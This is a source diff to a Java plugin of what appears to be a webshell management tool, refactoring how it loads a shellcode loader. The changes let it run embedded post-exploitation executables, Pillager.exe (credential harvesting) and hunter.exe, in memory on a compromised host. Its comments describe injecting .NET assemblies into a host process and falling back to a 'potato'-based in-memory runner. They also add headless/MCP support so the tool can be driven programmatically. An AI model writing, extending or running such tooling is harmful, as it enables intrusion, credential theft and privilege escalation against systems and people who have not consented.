@@ -286,10 +286,30 @@ public abstract class NewCmd implements Plugin {
         this.panel.add(tabbedPane);
     }
 
-    private void runExecutableButtonClick(ActionEvent actionEvent) {
-        if (this.loader == null) {
-            this.loader = this.getShellcodeLoader();
+    /**
+     * 取 ShellcodeLoader：优先用当前窗口里已加载的实例；MCP/headless 下 shellEntity
+     * 没有 Frame（getShellcodeLoader() 里 getFrame().getPlugin(...) 会 NPE），
+     * 退回到插件的 createLoader()，否则「内网信息获取」这类按钮点了毫无反应。
+     */
+    private ShellcodeLoader resolveLoader() {
+        if (this.loader != null) {
+            return this.loader;
         }
+        try {
+            this.loader = this.getShellcodeLoader();
+        } catch (Throwable ignored) {
+        }
+        if (this.loader == null) {
+            try {
+                this.loader = this.createLoader();
+            } catch (Throwable ignored) {
+            }
+        }
+        return this.loader;
+    }
+
+    private void runExecutableButtonClick(ActionEvent actionEvent) {
+        this.loader = this.resolveLoader();
 
         if (this.loader == null) {
             GOptionPane.showMessageDialog(UiFunction.getParentFrame(this.panel), "未找到loader");
@@ -316,43 +336,39 @@ public abstract class NewCmd implements Plugin {
     }
 
     private void informationButtonClick(ActionEvent actionEvent) {
-        if (this.loader == null) {
-            this.loader = this.getShellcodeLoader();
-        }
-
-        if (this.loader == null) {
-            GOptionPane.showMessageDialog(UiFunction.getParentFrame(this.panel), "未找到loader");
-        } else {
-            byte[] pe = functions.readInputStreamAutoClose(NewCmd.class.getResourceAsStream("assets/Pillager.exe"));
-
-            try {
-                byte[] result = this.loader.runNetPe((String)null, pe);
-                this.resultTextArea.append(new String(result));
-            } catch (Exception var4) {
-                GOptionPane.showMessageDialog(UiFunction.getParentFrame(this.panel), var4.getMessage());
-            }
-        }
-
+        runInfoTab("assets/Pillager.exe", null, "Pillager");
     }
 
     private void informationButton1Click(ActionEvent actionEvent) {
-        if (this.loader == null) {
-            this.loader = this.getShellcodeLoader();
-        }
+        runInfoTab("assets/hunter.exe", "all", "hunter");
+    }
 
+    /** 内网信息获取：失败原因写进结果区，不要只弹窗（弹窗失败/headless 就完全没痕迹）。 */
+    private void runInfoTab(String asset, String runArgs, String label) {
+        this.loader = this.resolveLoader();
         if (this.loader == null) {
+            this.resultTextArea.append("[!] 未找到 ShellcodeLoader，无法执行 " + label + "\n");
             GOptionPane.showMessageDialog(UiFunction.getParentFrame(this.panel), "未找到loader");
-        } else {
-            byte[] pe = functions.readInputStreamAutoClose(NewCmd.class.getResourceAsStream("assets/hunter.exe"));
-
-            try {
-                byte[] result = this.loader.runNetPe("all", pe);
-                this.resultTextArea.append(new String(result));
-            } catch (Exception var4) {
-                GOptionPane.showMessageDialog(UiFunction.getParentFrame(this.panel), var4.getMessage());
-            }
+            return;
         }
-
+        try {
+            byte[] pe = functions.readInputStreamAutoClose(NewCmd.class.getResourceAsStream(asset));
+            if (pe == null || pe.length == 0) {
+                this.resultTextArea.append("[!] 内置资源缺失: " + asset + "\n");
+                return;
+            }
+            byte[] result = this.loader.runNetPe(runArgs, pe);
+            if (result == null || result.length == 0) {
+                this.resultTextArea.append("[!] " + label + " 返回空：目标端没有回显"
+                        + "（AsmLoader 未加载 / 位数不符 / 宿主进程起不来）\n");
+            } else {
+                this.resultTextArea.append(new String(result));
+            }
+        } catch (Exception e) {
+            String msg = e.getMessage() == null ? e.getClass().getSimpleName() : e.getMessage();
+            this.resultTextArea.append("[!] " + label + " 执行异常: " + msg + "\n");
+            GOptionPane.showMessageDialog(UiFunction.getParentFrame(this.panel), msg);
+        }
     }
 
     private void cmdButtonClick(ActionEvent actionEvent) {
@@ -914,19 +930,17 @@ public abstract class NewCmd implements Plugin {
     }
 
     private String runInfo(String asset, String runArgs) {
-        if (this.shellEntity != null && this.shellEntity.getFrame() != null) {
-            if (this.loader == null) {
-                this.loader = this.getShellcodeLoader();
-            }
-            if (this.loader == null) return "未找到 ShellcodeLoader";
-        }
         try {
             byte[] pe = functions.readInputStreamAutoClose(NewCmd.class.getResourceAsStream(asset));
-            if (this.shellEntity != null && this.shellEntity.getFrame() != null) {
+            // 与 UI 同一条链：AsmLoader 在 payload 进程内起宿主并注入 .NET 程序集，
+            // 程序自己的 stdout 能顺着 evalFunc 回来。TH_TOOLS(potato) 起进程的
+            // STARTUPINFO 标准句柄为 NULL，只会拿回 potato 日志——只作最后兜底。
+            this.loader = this.resolveLoader();
+            if (this.loader != null) {
                 byte[] result = this.loader.runNetPe(runArgs, pe);
                 return this.encoding.Decoding(result);
             }
-            // MCP 无 frame: TH_TOOLS 内存执行 (PE->shellcode 转换后, 无界面选择)
+            // 拿不到 ShellcodeLoader 时兜底: TH_TOOLS 内存执行
             String cn = this.payload.getClass().getName().contains("csharp") ? "shells.plugins.csharp.TH_TOOLS" : "shells.plugins.java.TH_TOOLS";
             TH_TOOLS thTools = (TH_TOOLS) Class.forName(cn).newInstance();
             thTools.init(this.shellEntity);
